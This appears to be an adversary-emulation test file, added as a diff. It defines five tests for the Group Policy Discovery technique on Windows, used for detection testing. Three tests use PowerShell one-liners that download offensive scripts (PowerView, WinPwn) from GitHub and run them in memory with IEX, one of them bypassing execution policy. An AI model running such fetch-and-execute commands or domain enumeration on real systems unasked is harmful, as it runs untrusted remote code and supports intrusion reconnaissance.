@@ -1,0 +1,61 @@
+technique_id: T1615
+name: Group Policy Discovery
+platform: windows
+tests:
+- name: Display group policy information via gpresult
+  description: 'Uses the built-in Windows utility gpresult to display the Resultant
+    Set of Policy (RSoP) information for a remote user and computer
+
+    The /z parameter displays all available information about Group Policy. More parameters
+    can be found in the linked Microsoft documentation
+
+    https://docs.microsoft.com/en-us/windows-server/administration/windows-commands/gpresult
+
+    https://unit42.paloaltonetworks.com/emissary-trojan-changelog-did-operation-lotus-blossom-cause-it-to-evolve/
+
+    Turla has used the /z and /v parameters: https://www.welivesecurity.com/wp-content/uploads/2020/05/ESET_Turla_ComRAT.pdf'
+  command: 'gpresult /z
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Get-DomainGPO to display group policy information via PowerView
+  description: Use PowerView to Get-DomainGPO This will only work on Windows 10 Enterprise
+    and A DC Windows 2019.
+  command: powershell -nop -exec bypass -c "IEX (New-Object Net.WebClient).DownloadString('https://github.com/BC-SECURITY/Empire/blob/86921fbbf4945441e2f9d9e7712c5a6e96eed0f3/empire/server/data/module_source/situational_awareness/network/powerview.ps1');
+    Get-DomainGPO"
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - GPOAudit
+  description: Check domain Group policies for common misconfigurations using Grouper2
+    via GPOAudit function of WinPwn
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    GPOAudit -noninteractive -consoleoutput'
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - GPORemoteAccessPolicy
+  description: Enumerate remote access policies through group policy using GPORemoteAccessPolicy
+    function of WinPwn
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    GPORemoteAccessPolicy -consoleoutput -noninteractive'
+  cleanup: ''
+  input_arguments: {}
+- name: MSFT Get-GPO Cmdlet
+  description: 'The Get-GPO cmdlet gets one Group Policy Object (GPO) or all the GPOs
+    in a domain. Tested on Windows Server 2019 as a domain user with computer joined
+    to domain. Reference: https://docs.microsoft.com/en-us/powershell/module/grouppolicy/get-gpo?view=windowsserver2022-ps'
+  command: 'Get-GPO -Domain $ENV:userdnsdomain #{gpo_param} >> #{gpo_output}'
+  cleanup: del $env:temp\GPO_Output.txt -erroraction silentlycontinue
+  input_arguments:
+    gpo_output:
+      description: The output of the Get-GPO cmdlet
+      type: string
+      default: $env:temp\GPO_Output.txt
+    gpo_param:
+      description: You can specify a GPO by its display name or by its globally unique
+        identifier (GUID) to get a single GPO, or you can get all the GPOs in the
+        domain through the All parameter
+      type: string
+      default: -All
